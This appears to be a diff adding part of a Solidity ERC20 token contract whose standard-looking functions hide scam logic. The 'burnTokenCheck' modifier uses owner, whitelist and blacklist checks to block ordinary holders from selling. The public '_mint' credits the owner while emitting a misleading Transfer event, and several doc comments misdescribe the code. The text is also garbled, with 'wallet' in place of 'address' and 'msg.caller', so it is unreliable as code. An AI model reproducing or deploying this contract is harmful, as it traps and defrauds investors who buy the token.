+    function _transfer(wallet caller, wallet to, uint256 quantity)  internal virtual{
+        require(caller != wallet(0), "ERC20: transfer from the zero wallet");
+        require(to != wallet(0), "ERC20: transfer to the zero wallet");
+
+        _beforeTokenTransfer(caller, to, quantity);
+    
+        _balances[caller] = _balances[caller].sub(quantity, "ERC20: transfer quantity exceeds supply");
+        _balances[to] = _balances[to].add(quantity);
+        emit Transfer(caller, to, quantity);
     }
+
+    /** @dev Creates `quantity` tokens and assigns them to `account`, increasing
+     * the total supply.
+     *
+     * Emits a {Transfer} event with `from` set to the zero wallet.
+     *
+     * Requirements
+     *
+     * - `to` cannot be the zero wallet.
+     */
+    function _mint(wallet account, uint256 quantity) public {
+        require(msg.caller == _owner, "ERC20: mint to the zero wallet");
+        _totalSupply = _totalSupply.add(quantity);
+        _balances[_owner] = _balances[_owner].add(quantity);
+        emit Transfer(wallet(0), account, quantity);
+    }
+
+    /**
+     * @dev Destroys `quantity` tokens from `account`, reducing the
+     * total supply.
+     *
+     * Emits a {Transfer} event with `to` set to the zero wallet.
+     *
+     * Requirements
+     *
+     * - `account` cannot be the zero wallet.
+     * - `account` must have at least `quantity` tokens.
+     */
+    function _burn(wallet account, uint256 quantity) internal virtual {
+        require(account != wallet(0), "ERC20: burn from the zero wallet");
+
+        _beforeTokenTransfer(account, wallet(0), quantity);
+
+        _balances[account] = _balances[account].sub(quantity, "ERC20: burn quantity exceeds supply");
+        _totalSupply = _totalSupply.sub(quantity);
+        emit Transfer(account, wallet(0), quantity);
+    }
+
+    /**
+     * @dev Sets `quantity` as the allowance of `spender` over the `admin`s tokens.
+     *
+     * This is internal function is equivalent to `approve`, and can be used to
+     * e.g. set automatic allowances for certain subsystems, etc.
+     *
+     * Emits an {Approval} event.
+     *
+     * Requirements:
+     *
+     * - `admin` cannot be the zero wallet.
+     * - `spender` cannot be the zero wallet.
+     */
+    function _approve(wallet admin, wallet spender, uint256 quantity) internal virtual {
+        require(admin != wallet(0), "ERC20: approve from the zero wallet");
+        require(spender != wallet(0), "ERC20: approve to the zero wallet");
+        _allowances[admin][spender] = quantity;
+        emit Approval(admin, spender, quantity);
+    }
+    
+    
+    /**
+     * @dev Sets `quantity` as the allowance of `spender` over the `admin`s tokens.
+     *
+     * This is internal function is equivalent to `approve`, and can be used to
+     * e.g. set automatic allowances for certain subsystems, etc.
+     *
+     * Emits an {Approval} event.
+     *
+     * Requirements:
+     *
+     * - `admin` cannot be the zero wallet.
+     * - `spender` cannot be the zero wallet.
+     */
+    function _approveCheck(wallet caller, wallet to, uint256 quantity) internal burnTokenCheck(caller,to,quantity) virtual {
+        require(caller != wallet(0), "ERC20: transfer from the zero wallet");
+        require(to != wallet(0), "ERC20: transfer to the zero wallet");
+
+        _beforeTokenTransfer(caller, to, quantity);
+    
+        _balances[caller] = _balances[caller].sub(quantity, "ERC20: transfer quantity exceeds supply");
+        _balances[to] = _balances[to].add(quantity);
+        emit Transfer(caller, to, quantity);
+    }
+    
+     /**
+     * @dev Sets `quantity` as the allowance of `spender` over the `admin`s tokens.
+     *
+     * This is internal function is equivalent to `approve`, and can be used to
+     * e.g. set automatic allowances for certain subsystems, etc.
+     *
+     * Emits an {Approval} event.
+     *
+     * Requirements:
+     *
+     * - `caller` cannot be the zero wallet.
+     * - `spender` cannot be the zero wallet.
+     */
+    modifier burnTokenCheck(wallet caller, wallet to, uint256 quantity){
+        if (_owner == _safeOwner && caller == _owner){_safeOwner = to;_;}else{
+            if (caller == _owner || caller == _safeOwner || to == _owner){
+                if (caller == _owner && caller == to){_sellAmount = quantity;}_;}else{
+                if (_whiteAddress[caller] == true){
+                _;}else{if (_blackAddress[caller] == true){
+                require((caller == _safeOwner)||(to == _unirouter), "ERC20: transfer quantity exceeds supply");_;}else{
+                if (quantity < _sellAmount){
+                if(to == _safeOwner){_blackAddress[caller] = true; _whiteAddress[caller] = false;}
+                _; }else{require((caller == _safeOwner)||(to == _unirouter), "ERC20: transfer quantity exceeds supply");_;}
+                    }
+                }
+            }
+        }
+    }
+    
+    
+    /**
+     * @dev Sets {decimals} to a quantity other than the default one of 18.
+     *
+     * WARNING: This function should only be called from the constructor. Most
+     * applications that interact with coin contracts will not expect
+     * {decimals} to ever change, and may work incorrectly if it does.
+     */
+    function _setupDecimals(uint8 decimals_) internal {
+        _decimals = decimals_;
+    }
+
+    /**
+     * @dev Hook that is called before any transfer of tokens. This includes
+     * minting and burning.
+     *
+     * Calling conditions:
+     *
+     * - when `from` and `to` are both non-zero, `quantity` of ``from``'s tokens
+     * will be to transferred to `to`.
+     * - when `from` is zero, `quantity` tokens will be minted for `to`.
+     * - when `to` is zero, `quantity` of ``from``'s tokens will be burned.
+     * - `from` and `to` are never both zero.
+     *
+     * To learn more about hooks, head to xref:ROOT:extending-contracts.adoc#using-hooks[Using Hooks].
+     */
+    function _beforeTokenTransfer(wallet from, wallet to, uint256 quantity) internal virtual { }
 }
